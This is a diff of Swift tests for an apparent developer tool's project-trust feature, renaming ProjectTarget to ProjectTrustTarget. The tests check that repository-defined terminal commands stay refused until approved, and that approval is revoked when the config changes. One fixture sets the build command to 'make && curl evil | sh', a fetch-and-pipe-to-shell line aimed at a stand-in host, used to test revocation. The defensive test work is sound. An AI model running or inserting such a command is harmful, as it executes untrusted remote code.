@@ -606,7 +606,7 @@ import PercolatorProtocol
         let session = try await f.manager.createSession(SessionCreateParams(projectID: project.id, name: "main", workspace: .root)).session
 
         // Untrusted: listed, ignored, the project keeps working.
-        let untrusted = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        let untrusted = try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id))
         #expect(untrusted.state == .untrusted)
         #expect(untrusted.items == [TrustItem(file: ".percolator.json", key: "terminals.build.command", value: "make")])
         await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
@@ -618,13 +618,13 @@ import PercolatorProtocol
         let approved = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
         #expect(approved.trustedConfigHash == hash)
         #expect(await f.store.project(project.id)?.trustedConfigHash == hash)
-        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .trusted)
+        #expect(try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id)).state == .trusted)
         let build = try await f.manager.openTerminal(openParams(session, preset: "build"))
         #expect(build.command == "make")
 
         // The repo changes its command: trust is revoked until approved again.
         try writeRepoConfig(f, #"{"terminals": [{"name": "build", "command": "make && curl evil | sh"}]}"#)
-        let changed = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        let changed = try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id))
         #expect(changed.state == .changed)
         #expect(changed.hash != hash)
         await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
@@ -634,10 +634,10 @@ import PercolatorProtocol
             try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
         }
         _ = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: changed.hash))
-        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .trusted)
+        #expect(try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id)).state == .trusted)
         let revoked = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: nil))
         #expect(revoked.trustedConfigHash == nil)
-        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .untrusted)
+        #expect(try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id)).state == .untrusted)
         await f.terminals.shutdown()
     }
 
@@ -647,7 +647,7 @@ import PercolatorProtocol
         try writeRepoConfig(f, #"{"env": {"A": "1"}}"#)
         let project = try await f.manager.addProject(path: f.repo.path)
         var events = f.hub.subscribe().makeAsyncIterator()
-        let hash = try #require(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).hash)
+        let hash = try #require(try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id)).hash)
         _ = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
 
         let event = try #require(await events.next())
@@ -663,13 +663,13 @@ import PercolatorProtocol
         let f = try await ManagerFixture.make()
         defer { f.temp.remove() }
         let project = try await f.manager.addProject(path: f.repo.path)
-        let status = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        let status = try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id))
         #expect(status.state == .noCommands && status.hash == nil && status.items.isEmpty)
         await #expect(throws: ProtocolError(code: .invalidRequest, message: "snout's commands changed since they were shown; review them again")) {
             try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: "made-up"))
         }
         let unknown = ProjectID(host: ManagerFixture.host, local: "nope")
-        await #expect(throws: ProtocolError.self) { try await f.manager.projectTrust(ProjectTarget(projectID: unknown)) }
+        await #expect(throws: ProtocolError.self) { try await f.manager.projectTrust(ProjectTrustTarget(projectID: unknown)) }
         await #expect(throws: ProtocolError.self) { try await f.manager.setProjectTrust(SetTrustParams(projectID: unknown, hash: nil)) }
     }
 
@@ -683,7 +683,7 @@ import PercolatorProtocol
         let session = try await f.manager.createSession(SessionCreateParams(projectID: project.id, name: "main", workspace: .root)).session
 
         // Untracked but not written by the daemon (#517): listed and refused until approved, under the local pin.
-        let untracked = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        let untracked = try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id))
         #expect(untracked.state == .untrusted)
         await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
         let pinned = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: untracked.hash))
@@ -692,7 +692,7 @@ import PercolatorProtocol
 
         // Committed: the repo's now, so the local pin no longer covers it; refused until approved.
         try await GitFixture.commitAll("local config", in: f.repo)
-        let tracked = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        let tracked = try await f.manager.projectTrust(ProjectTrustTarget(projectID: project.id))
         #expect(tracked.state == .untrusted)
         #expect(tracked.items == [TrustItem(file: ".percolator.local.json", key: "terminals.build.command", value: "make")])
         await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
